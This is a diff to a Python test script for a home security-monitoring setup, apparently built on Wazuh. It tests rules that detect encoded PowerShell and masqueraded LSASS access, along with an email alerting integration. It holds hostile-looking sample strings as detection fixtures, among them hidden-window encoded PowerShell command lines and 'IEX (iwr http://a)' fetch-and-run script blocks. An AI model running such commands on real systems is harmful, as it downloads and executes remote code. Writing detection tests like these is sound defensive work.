@@ -5,8 +5,10 @@
 * rule IDs are unique and inside 100500-100599
 * every pcre2 pattern in the rules compiles (Python re is close enough to
   catch typos)
+* rule regex behaviour, incl. byte-mode (non-UTF) pcre2 for the Unicode dashes
 * the email integration builds an alert email, sends it to a fake SMTP
-  server, throttles a repeat, spools digest entries and flushes the digest
+  server, throttles a repeat (never level 13+), keeps alerts whose send
+  failed, spools digest entries, flushes the digest and retries a crashed batch
 
 Uses only the standard library; writes nothing outside a temp folder.
 """
@@ -24,6 +26,9 @@ from unittest import mock
 
 ROOT = Path(__file__).resolve().parents[1]
 failures = []
+# Some messages contain Unicode dashes; a Windows console (cp1252) can't print them.
+if hasattr(sys.stdout, "reconfigure"):
+    sys.stdout.reconfigure(errors="backslashreplace")
 
 
 def check(cond, msg):
@@ -99,6 +104,30 @@ check(matches(100520, "win.eventdata.targetImage", r"C:\\Windows\\System32\\lsas
 check(not matches(100520, "win.eventdata.sourceImage", r"C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe"), "100520 exclusion works with doubled backslashes")
 check(matches(100533, "win.eventdata.targetObject", r"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\DisableAntiSpyware"), "100533 matches doubled backslashes")
 
+# 100520: exclusions are anchored to the real full path, not just the file name.
+SRC = "win.eventdata.sourceImage"
+for path in (r"C:\Users\x\svchost.exe", r"C:\Users\bob\Downloads\svchost.exe", r"C:\\Users\\bob\\Downloads\\svchost.exe",
+             r"C:\Windows\System32\taskmgr.exe", r"C:\Users\bob\AppData\Local\Microsoft\Windows Defender\x.exe",
+             r"C:\Users\bob\ossec-agent\wazuh-agent.exe", r"C:\Temp\Windows\System32\svchost.exe"):
+    check(matches(100520, SRC, path), f"100520 flags masqueraded/unknown LSASS opener {path}")
+for path in (r"C:\Windows\System32\svchost.exe", r"C:\\Windows\\System32\\svchost.exe", r"C:\Windows\system32\csrss.exe",
+             r"C:\Windows\System32\wininit.exe", r"C:\Windows\System32\wbem\WmiPrvSE.exe",
+             r"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25110.5-0\MsMpEng.exe",
+             r"C:\Program Files\Windows Defender\MsMpEng.exe",
+             r"C:\Program Files\Windows Defender Advanced Threat Protection\MsSense.exe",
+             r"C:\Program Files (x86)\ossec-agent\wazuh-agent.exe", r"C:\Program Files\VMware\VMware Tools\vmtoolsd.exe"):
+    check(not matches(100520, SRC, path), f"100520 excludes the real {path}")
+
+# .gitignore must not hide files in tests/ (test_*.py was ignored everywhere).
+import subprocess  # noqa: E402
+try:
+    ignored = subprocess.run(["git", "-C", str(ROOT), "check-ignore", "-q", "tests/test_example.py"]).returncode == 0
+    check(not ignored, "tests/test_example.py is not git-ignored")
+    check(subprocess.run(["git", "-C", str(ROOT), "check-ignore", "-q", "test_creds.py"]).returncode == 0,
+          "a test_*.py at the repo root is still git-ignored (may hold real credentials)")
+except FileNotFoundError:
+    print("skip .gitignore check: git not installed")
+
 # ------------------------------------------------------------ email integration
 spec = importlib.util.spec_from_file_location("custom_email", ROOT / "wazuh/integrations/custom-email.py")
 ce = importlib.util.module_from_spec(spec)
@@ -107,6 +136,41 @@ spec.loader.exec_module(ce)
 tmp = tempfile.mkdtemp(prefix="homesoc-")
 ce.STATE_DIR = os.path.join(tmp, "state")
 ce.LOG_FILE = os.path.join(tmp, "integrations.log")
+
+# ---- 100501 and decode_encoded_command share one pattern
+RULES_RAW = (ROOT / "wazuh/rules/local_rules.xml").read_bytes()
+enc_field = next(f.text for f in by_id[100501].iter("field") if f.get("name") == "win.eventdata.commandLine")
+check(enc_field == getattr(ce, "ENCODED_COMMAND_PATTERN", None), "rule 100501 uses exactly ce.ENCODED_COMMAND_PATTERN")
+for ch in ("\u2013", "\u2014", "\u2015"):
+    check(ch.encode("utf-8") in RULES_RAW, f"local_rules.xml holds U+{ord(ch):04X} as UTF-8 bytes")
+
+B64 = "ZQBjAGgAbwAgAHQAZQBzAHQA"  # "echo test" in UTF-16LE
+ENC_POSITIVE = [f"powershell.exe {flag} {B64}" for flag in (
+    "-e", "-ec", "-en", "-enc", "-enco", "-EncodedC", "-encodedcom", "-EncodedComman", "-EncodedCommand",
+    "/enc", "\u2013enc", "\u2014EncodedCommand", "\u2015e", "\u2013EncodedC")] + [
+    f'powershell -enc "{B64}"', f"powershell -enc '{B64}'", f'powershell -enc \\"{B64}\\"',
+    f'powershell -NoP \u2014encodedcom "{B64}"',
+    f'C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe -nop -w hidden -enc {B64}']
+ENC_NEGATIVE = [
+    "powershell -ExecutionPolicy Bypass -File x.ps1", "powershell -ep bypass -c Get-Date",
+    "powershell -ex Bypass -c Get-Date", "powershell \u2013ExecutionPolicy Bypass -File x.ps1",
+    "powershell \u2013ep bypass -File C:\\Scripts\\LongScriptName1234.ps1",
+    f"powershell -EncodedCommandX {B64}", "powershell -enc short", "powershell -Command Get-ChildItem C:\\Windows"]
+
+
+def enc_hit(value, as_bytes=False):
+    # Wazuh compiles pcre2 without PCRE2_UTF, i.e. byte by byte: test that mode too.
+    if as_bytes:
+        return re.search(enc_field.encode("utf-8"), value.encode("utf-8")) is not None
+    return re.search(enc_field, value) is not None
+
+
+for cmd in ENC_POSITIVE:
+    check(enc_hit(cmd) and enc_hit(cmd, as_bytes=True), f"100501 matches {cmd!r} (text and byte mode)")
+    check(ce.decode_encoded_command(cmd) == "echo test", f"decoder decodes {cmd!r}")
+for cmd in ENC_NEGATIVE:
+    check(not enc_hit(cmd) and not enc_hit(cmd, as_bytes=True), f"100501 ignores {cmd!r}")
+    check(ce.decode_encoded_command(cmd) is None, f"decoder ignores {cmd!r}")
 cfg = {"EMAIL_USER": "lab@example.com", "EMAIL_PASS": "x", "EMAIL_TO": "me@example.com",
        "SMTP_HOST": "smtp.example.com", "SMTP_PORT": "587", "ALERT_TIMEZONE": "Asia/Jerusalem",
        "DASHBOARD_URL": "https://10.0.0.1", "THROTTLE_SECONDS": "300"}
@@ -210,6 +274,109 @@ for quiet, expect_mail in (("true", False), ("false", True)):
     if quiet == "true":
         spooled = [n for n in os.listdir(ce.STATE_DIR) if n.startswith("digest-")]
         check(len(spooled) == 1, "quietened alert is kept for the digest")
+
+
+# ---- SMTP failure: alert goes to the digest, throttle is not armed
+class BrokenSMTP(FakeSMTP):
+    def login(self, u, p): raise smtplib.SMTPAuthenticationError(535, b"bad credentials")
+
+
+def run_alert(alert, smtp, conf=None):
+    with open(alert_file, "w") as fh:
+        json.dump(alert, fh)
+    with mock.patch.object(smtplib, "SMTP", smtp), mock.patch.object(ce, "load_env", lambda: dict(conf or cfg)):
+        ce.main(["x", alert_file, "", ""])
+
+
+def throttle_state():
+    try:
+        with open(os.path.join(ce.STATE_DIR, "throttle.json"), encoding="utf-8") as fh:
+            return json.load(fh)
+    except OSError:
+        return {}
+
+
+def spooled_entries():
+    out = []
+    for n in sorted(os.listdir(ce.STATE_DIR)):
+        if n.startswith("digest-") and n.endswith(".jsonl"):
+            with open(os.path.join(ce.STATE_DIR, n), encoding="utf-8") as fh:
+                out += [json.loads(line) for line in fh if line.strip()]
+    return out
+
+
+ce.STATE_DIR = tempfile.mkdtemp(prefix="homesoc-fail-")
+sent.clear()
+try:
+    run_alert(ce.SAMPLE_ALERT, BrokenSMTP)
+    crashed = False
+except BaseException as exc:  # noqa: BLE001 - SystemExit included on purpose
+    crashed = exc
+check(not crashed, f"failed SMTP send does not crash the integration ({crashed!r})")
+check(throttle_state() == {}, "failed send does not write the throttle state")
+failed = [e for e in spooled_entries() if e.get("send_failed")]
+check(len(failed) == 1 and failed[0]["rule_id"] == "100501", "failed alert is spooled with send_failed=true")
+check("send failed" in open(ce.LOG_FILE, encoding="utf-8").read(), "failed send is logged")
+run_alert(ce.SAMPLE_ALERT, FakeSMTP)
+check(len(sent) == 1, "the next identical alert after a failed send is still emailed")
+check(len(throttle_state()) == 1, "successful send records the throttle time")
+with mock.patch.object(smtplib, "SMTP", FakeSMTP), mock.patch.object(ce, "load_env", lambda: dict(cfg)):
+    ce.main(["x", "--flush-digest", "--all"])
+dig = sent[-1].get_body(("plain",)).get_content() if len(sent) == 2 else ""
+check("FAILED" in sent[-1]["Subject"] if len(sent) == 2 else False, "digest subject flags failed alert emails")
+check(dig.find("could not be emailed") != -1 and dig.find("could not be emailed") < dig.find("1x"),
+      "failed sends are listed at the top of the digest")
+check("FAILED" not in ce.build_digest_email("2020-01-01", [{"time": "2020-01-01T09:00:00+02:00", "agent": "R",
+      "rule_id": "100500", "command": "powershell"}], cfg)["Subject"], "digest without failures has a plain subject")
+
+# Missing mail settings is a failed send too (sys.exit used to bypass the spool).
+ce.STATE_DIR = tempfile.mkdtemp(prefix="homesoc-nocfg-")
+try:
+    run_alert(ce.SAMPLE_ALERT, FakeSMTP, conf={k: v for k, v in cfg.items() if k != "EMAIL_PASS"})
+    crashed = False
+except BaseException as exc:  # noqa: BLE001
+    crashed = exc
+check(not crashed and any(e.get("send_failed") for e in spooled_entries()),
+      f"missing EMAIL_PASS: alert is spooled as send_failed ({crashed!r})")
+
+# ---- Throttle: never for level >= 13; key includes the payload
+ce.STATE_DIR = tempfile.mkdtemp(prefix="homesoc-thr-")
+sent.clear()
+crit = json.loads(json.dumps(ce.SAMPLE_ALERT))
+crit["rule"].update(id="100510", level=14)
+run_alert(crit, FakeSMTP)
+run_alert(crit, FakeSMTP)
+check(len(sent) == 2, "level 14 alerts are never throttled")
+sent.clear()
+other = json.loads(json.dumps(ce.SAMPLE_ALERT))
+other["data"]["win"]["eventdata"]["commandLine"] = "powershell.exe -enc ZABpAHIAIABDADoAXAA="
+run_alert(ce.SAMPLE_ALERT, FakeSMTP)
+run_alert(other, FakeSMTP)
+run_alert(other, FakeSMTP)
+check(len(sent) == 2, "same rule with a different command line still emails; an exact repeat is throttled")
+sb1 = {"rule": {"id": "100511", "level": 12}, "agent": {"name": "REXY"},
+       "data": {"win": {"eventdata": {"scriptBlockText": "IEX (iwr http://a)"}}}}
+sb2 = json.loads(json.dumps(sb1))
+sb2["data"]["win"]["eventdata"]["scriptBlockText"] = "IEX (iwr http://b)"
+check(ce.throttle_key(sb1) != ce.throttle_key(sb2), "throttle key differs for different script blocks")
+check(re.fullmatch(r"REXY\|100511\|[0-9a-f]{12}", ce.throttle_key(sb1) or "") is not None,
+      f"throttle key is agent|rule|sha1[:12] ({ce.throttle_key(sb1)})")
+
+# ---- A digest batch left as .sending by a crashed flush is retried, not overwritten
+ce.STATE_DIR = tempfile.mkdtemp(prefix="homesoc-crash-")
+sent.clear()
+line = {"time": "2020-02-02T09:00:00+02:00", "agent": "REXY", "rule_id": "100500", "command": "powershell -c crashed"}
+with open(os.path.join(ce.STATE_DIR, "digest-2020-02-02.jsonl.sending"), "w", encoding="utf-8") as fh:
+    fh.write(json.dumps(line) + "\n")
+with open(os.path.join(ce.STATE_DIR, "digest-2020-02-02.jsonl"), "w", encoding="utf-8") as fh:
+    fh.write(json.dumps(dict(line, command="powershell -c newer")) + "\n")
+with mock.patch.object(smtplib, "SMTP", FakeSMTP):
+    ce.flush_digest(cfg)
+body = sent[0].get_body(("plain",)).get_content() if sent else ""
+check(len(sent) == 1 and "crashed" in body and "newer" in body,
+      "leftover .sending batch is merged back and sent with the new entries")
+check(os.listdir(ce.STATE_DIR) == [] or all(not n.startswith("digest-") for n in os.listdir(ce.STATE_DIR)),
+      "no digest files left after the retry")
 
 print()
 if failures:
